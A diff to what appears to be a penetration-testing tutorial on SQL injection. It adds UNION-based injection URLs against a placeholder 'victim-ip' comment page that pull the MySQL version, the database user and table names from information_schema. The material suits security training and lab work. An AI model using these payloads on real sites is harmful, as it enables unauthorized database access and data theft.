@@ -23,5 +23,10 @@ If we have 6 columns, we can check which columns are display.
 * http://victim_ip/comment.php?id=738 **union all select 1,2,3,4,5,6**
 
 ## 5. Extracting the data form the database
+Assume 5th column can be shown.
+* Get MySql version: http://victim-ip/comment.php?id=738 union all select 1,2,3,4,@@version,6
+* Get Mysql user: http://victim-ip/comment.php?id=738 union all select 1,2,3,4,user(),6
+* Get all table names: http://victim-ip/comment.php?id=738 union all select 1,2,3,4,table_name,6 FROM
+information_schema.tables
 
 ## 6. Use SQL Injection for code execution
